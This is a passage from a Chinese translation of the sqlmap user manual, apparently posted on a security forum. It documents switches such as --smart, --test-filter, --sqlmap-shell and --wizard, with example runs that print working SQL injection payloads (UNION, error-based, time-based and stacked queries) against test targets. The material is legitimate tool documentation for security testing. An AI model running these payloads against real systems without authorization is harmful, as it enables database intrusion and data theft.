+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Barracuda Web Application F
+irewall (Barracuda Networks)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'webApp.secure (webScurity)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Proventia Web Application S
+ecurity (IBM)'
+[xx:xx:23] [DEBUG] declared web page charset 'iso-8859-1'
+[xx:xx:23] [DEBUG] page not found (404)
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'KS-WAF (Knownsec)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'NetScaler (Citrix Systems)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'Jiasule Web Application Fir
+ewall (Jiasule)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'WebKnight Application Firew
+all (AQTRONIX)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'AppWall (Radware)'
+[xx:xx:23] [DEBUG] checking for WAF/IDS/IPS product 'ModSecurity: Open Source We
+b Application Firewall (Trustwave)'
+[xx:xx:23] [CRITICAL] WAF/IDS/IPS identified 'ModSecurity: Open Source Web Appli
+cation Firewall (Trustwave)'. Please consider usage of tamper scripts (option '-
+-tamper')
+[...]
+
+</code></pre>
+<h3>跳过启发式检测 WAF/IPS/IDS 保护</h3>
+<p>开关：<code>--skip-waf</code></p>
+<p>默认情况下，sqlmap 自动在一个启动请求中发送一个虚假的参数值，其中包含一个有意“可疑”的 SQL 注入 payload（例如：<code>...&amp;foobar=AND 1=1 UNION ALL SELECT 1,2,3,table_name FROM information_schema.tables WHERE 2&gt;1</code>）。如果目标响应与原始请求响应不同，那么它很可能存在保护机制。如果有任何问题，用户可以使用开关 <code>--skip-waf</code> 来禁用此机制。</p>
+<h3>伪装智能手机</h3>
+<p>开关：<code>--mobile</code></p>
+<p>有时 Web 服务器向手机提供的是不同于电脑的接口。在这种情况下，你可以强制使用预定义好的智能手机 HTTP User-Agent 头部值。使用此开关，sqlmap 将询问你选择一种流行的智能手机，它将在当前运行中进行伪装。</p>
+<p>运行示例：</p>
+<pre><code>$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --mobile
+[...]
+which smartphone do you want sqlmap to imitate through HTTP User-Agent header?
+[1] Apple iPhone 4s (default)
+[2] BlackBerry 9900
+[3] Google Nexus 7
+[4] HP iPAQ 6365
+[5] HTC Sensation
+[6] Nokia N97
+[7] Samsung Galaxy S
+&gt; 1
+[...]
+
+</code></pre>
+<h3>离线工作模式（仅使用会话数据）</h3>
+<p>开关：<code>--offline</code></p>
+<p>使用开关 <code>--offline</code>，sqlmap 在数据枚举中将仅使用上一个会话的数据。这基本上意味着在这样的运行过程中是零连接尝试的。</p>
+<h3>安全地删除输出目录中所有内容</h3>
+<p>开关：<code>--purge-output</code></p>
+<p>如果用户决定安全删除 <code>output</code> 目录中所有的内容，包括之前 sqlmap 运行过的所有目标详细信息，可以使用开关 <code>--purge-output</code>。在清除时，<code>output</code> 目录中的（子）目录中的所有文件将被随机数据覆盖、截断和被重命名为随机名，（子）目录也将被重命名为随机名，最后整个目录树将被删除。</p>
+<p>运行示例：</p>
+<pre><code>$ python sqlmap.py --purge-output -v 3
+[...]
+[xx:xx:55] [INFO] purging content of directory '/home/user/sqlmap/output'...
+[xx:xx:55] [DEBUG] changing file attributes
+[xx:xx:55] [DEBUG] writing random data to files
+[xx:xx:55] [DEBUG] truncating files
+[xx:xx:55] [DEBUG] renaming filenames to random values
+[xx:xx:55] [DEBUG] renaming directory names to random values
+[xx:xx:55] [DEBUG] deleting the whole directory tree
+[...]
+
+</code></pre>
+<h3>只有在使用启发式检测时才进行彻底的测试</h3>
+<p>开关：<code>--smart</code></p>
+<p>某些情况下，用户拥有大量潜在目标 URL（例如：使用选项 <code>-m</code>）列表，同时他想要尽快找到易受攻击的目标。如果使用了开关 <code>--smart</code>，则只有能引发 DBMS 错误的参数会在进一步的扫描中被使用。否则会被跳过。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/get_int.php?ca=17&amp;use\
+r=foo&amp;id=1" --batch --smart
+[...]
+[xx:xx:14] [INFO] testing if GET parameter 'ca' is dynamic
+[xx:xx:14] [WARNING] GET parameter 'ca' does not appear dynamic
+[xx:xx:14] [WARNING] heuristic (basic) test shows that GET parameter 'ca' might 
+not be injectable
+[xx:xx:14] [INFO] skipping GET parameter 'ca'
+[xx:xx:14] [INFO] testing if GET parameter 'user' is dynamic
+[xx:xx:14] [WARNING] GET parameter 'user' does not appear dynamic
+[xx:xx:14] [WARNING] heuristic (basic) test shows that GET parameter 'user' migh
+t not be injectable
+[xx:xx:14] [INFO] skipping GET parameter 'user'
+[xx:xx:14] [INFO] testing if GET parameter 'id' is dynamic
+[xx:xx:14] [INFO] confirming that GET parameter 'id' is dynamic
+[xx:xx:14] [INFO] GET parameter 'id' is dynamic
+[xx:xx:14] [WARNING] reflective value(s) found and filtering out
+[xx:xx:14] [INFO] heuristic (basic) test shows that GET parameter 'id' might be 
+injectable (possible DBMS: 'MySQL')
+[xx:xx:14] [INFO] testing for SQL injection on GET parameter 'id'
+heuristic (parsing) test showed that the back-end DBMS could be 'MySQL'. Do you 
+want to skip test payloads specific for other DBMSes? [Y/n] Y
+do you want to include all tests for 'MySQL' extending provided level (1) and ri
+sk (1)? [Y/n] Y
+[xx:xx:14] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[xx:xx:14] [INFO] GET parameter 'id' is 'AND boolean-based blind - WHERE or HAVI
+NG clause' injectable 
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.0 AND error-based - WHERE or HAVING clause
+'
+[xx:xx:14] [INFO] GET parameter 'id' is 'MySQL &gt;= 5.0 AND error-based - WHERE or
+ HAVING clause' injectable 
+[xx:xx:14] [INFO] testing 'MySQL inline queries'
+[xx:xx:14] [INFO] testing 'MySQL &gt; 5.0.11 stacked queries'
+[xx:xx:14] [INFO] testing 'MySQL &lt; 5.0.12 stacked queries (heavy query)'
+[xx:xx:14] [INFO] testing 'MySQL &gt; 5.0.11 AND time-based blind'
+[xx:xx:24] [INFO] GET parameter 'id' is 'MySQL &gt; 5.0.11 AND time-based blind' in
+jectable 
+[xx:xx:24] [INFO] testing 'MySQL UNION query (NULL) - 1 to 20 columns'
+[xx:xx:24] [INFO] automatically extending ranges for UNION query injection techn
+ique tests as there is at least one other potential injection technique found
+[xx:xx:24] [INFO] ORDER BY technique seems to be usable. This should reduce the 
+time needed to find the right number of query columns. Automatically extending t
+he range for current UNION query injection technique test
+[xx:xx:24] [INFO] target URL appears to have 3 columns in query
+[xx:xx:24] [INFO] GET parameter 'id' is 'MySQL UNION query (NULL) - 1 to 20 colu
+mns' injectable
+[...]
+
+</code></pre>
+<h3>根据 payloads 和/或标题选择（或跳过）测试</h3>
+<p>选项：<code>--test-filter</code></p>
+<p>如果你想根据 payloads 和/或标题过滤测试，可以使用此选项。例如，要测试所有包含 <code>ROW</code> 关键字的 payloads，可以使用 <code>--test-filter=ROW</code>。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.128/sqlmap/mysql/get_int.php?id=1" --b\
+atch --test-filter=ROW
+[...]
+[xx:xx:39] [INFO] GET parameter 'id' is dynamic
+[xx:xx:39] [WARNING] reflective value(s) found and filtering out
+[xx:xx:39] [INFO] heuristic (basic) test shows that GET parameter 'id' might be 
+injectable (possible DBMS: 'MySQL')
+[xx:xx:39] [INFO] testing for SQL injection on GET parameter 'id'
+[xx:xx:39] [INFO] testing 'MySQL &gt;= 4.1 AND error-based - WHERE or HAVING clause
+'
+[xx:xx:39] [INFO] GET parameter 'id' is 'MySQL &gt;= 4.1 AND error-based - WHERE or
+ HAVING clause' injectable 
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any
+)? [y/N] N
+sqlmap identified the following injection points with a total of 3 HTTP(s) reque
+sts:
+---
+Place: GET
+Parameter: id
+    Type: error-based
+    Title: MySQL &gt;= 4.1 AND error-based - WHERE or HAVING clause
+    Payload: id=1 AND ROW(4959,4971)&gt;(SELECT COUNT(*),CONCAT(0x3a6d70623a,(SELEC
+T (C
+    ASE WHEN (4959=4959) THEN 1 ELSE 0 END)),0x3a6b7a653a,FLOOR(RAND(0)*2))x FRO
+M (S
+    ELECT 4706 UNION SELECT 3536 UNION SELECT 7442 UNION SELECT 3470)a GROUP BY 
+x)
+---
+[...]
+
+</code></pre>
+<p>选项：<code>--test-skip=TEST</code></p>
+<p>如果你想根据 payloads 和/或标题跳过测试，可以使用此选项。例如，想要跳过包含 <code>BENCHMARK</code> 关键字的 payloads，可以使用 <code>--test-skip=BENCHMARK</code>。</p>
+<h3>交互式 sqlmap shell</h3>
+<p>开关：<code>--sqlmap-shell</code></p>
+<p>使用开关 <code>--sqlmap-shell</code>，用户可以看到交互式的 sqlmap shell，它具有所有以前运行的历史记录，包括使用过的选项和/或开关：</p>
+<pre><code>$ python sqlmap.py --sqlmap-shell
+sqlmap-shell&gt; -u "http://testphp.vulnweb.com/artists.php?artist=1" --technique=\
+BEU --batch
+         _
+ ___ ___| |_____ ___ ___  {1.0-dev-2188502}
+|_ -| . | |     | .'| . |
+|___|_  |_|_|_|_|__,|  _|
+      |_|           |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
+ consent is illegal. It is the end user's responsibility to obey all applicable 
+local, state and federal laws. Developers assume no liability and are not respon
+sible for any misuse or damage caused by this program
+
+[*] starting at xx:xx:11
+
+[xx:xx:11] [INFO] testing connection to the target URL
+[xx:xx:12] [INFO] testing if the target URL is stable
+[xx:xx:13] [INFO] target URL is stable
+[xx:xx:13] [INFO] testing if GET parameter 'artist' is dynamic
+[xx:xx:13] [INFO] confirming that GET parameter 'artist' is dynamic
+[xx:xx:13] [INFO] GET parameter 'artist' is dynamic
+[xx:xx:13] [INFO] heuristic (basic) test shows that GET parameter 'artist' might
+ be injectable (possible DBMS: 'MySQL')
+[xx:xx:13] [INFO] testing for SQL injection on GET parameter 'artist'
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads sp
+ecific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending 
+provided level (1) and risk (1) values? [Y/n] Y
+[xx:xx:13] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[xx:xx:13] [INFO] GET parameter 'artist' seems to be 'AND boolean-based blind - 
+WHERE or HAVING clause' injectable 
+[xx:xx:13] [INFO] testing 'MySQL &gt;= 5.0 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause'
+[xx:xx:13] [INFO] testing 'MySQL &gt;= 5.0 OR error-based - WHERE, HAVING, ORDER BY
+ or GROUP BY clause'
+[xx:xx:13] [INFO] testing 'MySQL &gt;= 5.1 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause (EXTRACTVALUE)'
+[xx:xx:13] [INFO] testing 'MySQL &gt;= 5.1 OR error-based - WHERE, HAVING, ORDER BY
+ or GROUP BY clause (EXTRACTVALUE)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.1 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause (UPDATEXML)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.1 OR error-based - WHERE, HAVING, ORDER BY
+ or GROUP BY clause (UPDATEXML)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.5 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause (EXP)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.5 OR error-based - WHERE, HAVING clause (E
+XP)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.5 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause (BIGINT UNSIGNED)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.5 OR error-based - WHERE, HAVING clause (B
+IGINT UNSIGNED)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 4.1 AND error-based - WHERE, HAVING, ORDER B
+Y or GROUP BY clause'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 4.1 OR error-based - WHERE, HAVING clause'
+[xx:xx:14] [INFO] testing 'MySQL OR error-based - WHERE or HAVING clause'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.1 error-based - PROCEDURE ANALYSE (EXTRACT
+VALUE)'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.0 error-based - Parameter replace'
+[xx:xx:14] [INFO] testing 'MySQL &gt;= 5.1 error-based - Parameter replace (EXTRACT
+VALUE)'
+[xx:xx:15] [INFO] testing 'MySQL &gt;= 5.1 error-based - Parameter replace (UPDATEX
+ML)'
+[xx:xx:15] [INFO] testing 'MySQL &gt;= 5.5 error-based - Parameter replace (EXP)'
+[xx:xx:15] [INFO] testing 'MySQL &gt;= 5.5 error-based - Parameter replace (BIGINT 
+UNSIGNED)'
+[xx:xx:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[xx:xx:15] [INFO] automatically extending ranges for UNION query injection techn
+ique tests as there is at least one other (potential) technique found
+[xx:xx:15] [INFO] ORDER BY technique seems to be usable. This should reduce the 
+time needed to find the right number of query columns. Automatically extending t
+he range for current UNION query injection technique test
+[xx:xx:15] [INFO] target URL appears to have 3 columns in query
+[xx:xx:16] [INFO] GET parameter 'artist' is 'Generic UNION query (NULL) - 1 to 2
+0 columns' injectable
+GET parameter 'artist' is vulnerable. Do you want to keep testing the others (if
+ any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 39 HTTP(s) re
+quests:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 5707=5707
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
+26d58446f634454616a4c647a6c6a69566e584e454c64666f6861466e697a5069,0x716a786a71),
+NULL,NULL-- -
+---
+[xx:xx:16] [INFO] testing MySQL
+[xx:xx:16] [INFO] confirming MySQL
+[xx:xx:16] [INFO] the back-end DBMS is MySQL
+web application technology: Nginx, PHP 5.3.10
+back-end DBMS: MySQL &gt;= 5.0.0
+[xx:xx:16] [INFO] fetched data logged to text files under '/home/stamparm/.sqlma
+p/output/testphp.vulnweb.com'
+sqlmap-shell&gt; -u "http://testphp.vulnweb.com/artists.php?artist=1" --banner
+         _
+ ___ ___| |_____ ___ ___  {1.0-dev-2188502}
+|_ -| . | |     | .'| . |
+|___|_  |_|_|_|_|__,|  _|
+      |_|           |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
+ consent is illegal. It is the end user's responsibility to obey all applicable 
+local, state and federal laws. Developers assume no liability and are not respon
+sible for any misuse or damage caused by this program
+
+[*] starting at xx:xx:25
+
+[xx:xx:26] [INFO] resuming back-end DBMS 'mysql' 
+[xx:xx:26] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 5707=5707
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
+26d58446f634454616a4c647a6c6a69566e584e454c64666f6861466e697a5069,0x716a786a71),
+NULL,NULL-- -
+---
+[xx:xx:26] [INFO] the back-end DBMS is MySQL
+[xx:xx:26] [INFO] fetching banner
+web application technology: Nginx, PHP 5.3.10
+back-end DBMS operating system: Linux Ubuntu
+back-end DBMS: MySQL 5
+banner:    '5.1.73-0ubuntu0.10.04.1'
+[xx:xx:26] [INFO] fetched data logged to text files under '/home/stamparm/.sqlma
+p/output/testphp.vulnweb.com' 
+sqlmap-shell&gt; exit
+
+</code></pre>
+<h3>适合初学者使用的向导界面</h3>
+<p>开关：<code>--wizard</code></p>
+<p>sqlmap 为初学者提供了一个向导界面，它使用包含尽可能少的问题的简单工作流。如果用户输入目标 URL 并使用了默认设置（例如：按 <code>Enter</code>），则应该在工作流结束时正确设置 sqlmap 运行环境。</p>
+<p>针对 Microsoft SQL Server 目标的示例：</p>
+<pre><code>$ python sqlmap.py --wizard
+
+    sqlmap/1.0-dev-2defc30 - automatic SQL injection and database takeover tool
+    http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
+ consent is illegal. It is the end user's responsibility to obey all applicable 
+local, state and federal laws. Developers assume no liability and are not respon
+sible for any misuse or damage caused by this program
+
+[*] starting at xx:xx:26
+
+Please enter full target URL (-u): http://192.168.21.129/sqlmap/mssql/iis/get_in
+t.asp?id=1
+POST data (--data) [Enter for None]: 
+Injection difficulty (--level/--risk). Please choose:
+[1] Normal (default)
+[2] Medium
+[3] Hard
+&gt; 1
+Enumeration (--banner/--current-user/etc). Please choose:
+[1] Basic (default)
+[2] Smart
+[3] All
+&gt; 1
+
+sqlmap is running, please wait..
+
+heuristic (parsing) test showed that the back-end DBMS could be 'Microsoft SQL S
+erver'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+do you want to include all tests for 'Microsoft SQL Server' extending provided l
+evel (1) and risk (1)? [Y/n] Y
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any
+)? [y/N] N
+sqlmap identified the following injection points with a total of 25 HTTP(s) requ
+ests:
+---
+Place: GET
+Parameter: id
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1 AND 2986=2986
+
+    Type: error-based
+    Title: Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause
+    Payload: id=1 AND 4847=CONVERT(INT,(CHAR(58)+CHAR(118)+CHAR(114)+CHAR(100)+C
+HAR(58)+(SELECT (CASE WHEN (4847=4847) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(58
+)+CHAR(111)+CHAR(109)+CHAR(113)+CHAR(58)))
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: id=1 UNION ALL SELECT NULL,NULL,CHAR(58)+CHAR(118)+CHAR(114)+CHAR(1
+00)+CHAR(58)+CHAR(70)+CHAR(79)+CHAR(118)+CHAR(106)+CHAR(87)+CHAR(101)+CHAR(119)+
+CHAR(115)+CHAR(114)+CHAR(77)+CHAR(58)+CHAR(111)+CHAR(109)+CHAR(113)+CHAR(58)-- 
+
+    Type: stacked queries
+    Title: Microsoft SQL Server/Sybase stacked queries
+    Payload: id=1; WAITFOR DELAY '0:0:5'--
+
+    Type: AND/OR time-based blind
+    Title: Microsoft SQL Server/Sybase time-based blind
+    Payload: id=1 WAITFOR DELAY '0:0:5'--
+
+    Type: inline query
+    Title: Microsoft SQL Server/Sybase inline queries
+    Payload: id=(SELECT CHAR(58)+CHAR(118)+CHAR(114)+CHAR(100)+CHAR(58)+(SELECT 
+(CASE WHEN (6382=6382) THEN CHAR(49) ELSE CHAR(48) END))+CHAR(58)+CHAR(111)+CHAR
+(109)+CHAR(113)+CHAR(58))
+---
+web server operating system: Windows XP
+web application technology: ASP, Microsoft IIS 5.1
+back-end DBMS operating system: Windows XP Service Pack 2
+back-end DBMS: Microsoft SQL Server 2005
+banner:
+---
+Microsoft SQL Server 2005 - 9.00.1399.06 (Intel X86) 
+    Oct 14 2005 00:33:37 
+    Copyright (c) 1988-2005 Microsoft Corporation
+    Express Edition on Windows NT 5.1 (Build 2600: Service Pack 2)
+---
+current user:    'sa'
+current database:    'testdb'
+current user is DBA:    True
+
+[*] shutting down at xx:xx:52
+</code></pre>
+</details>
+<hr>
+<p><em>参考来源<a href="https://www.gitbook.com/book/octobug/sqlmap-wiki-zhcn" rel="noopener noreferrer nofollow ugc">sqlmap用户手册</a></em></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>2</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=15">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
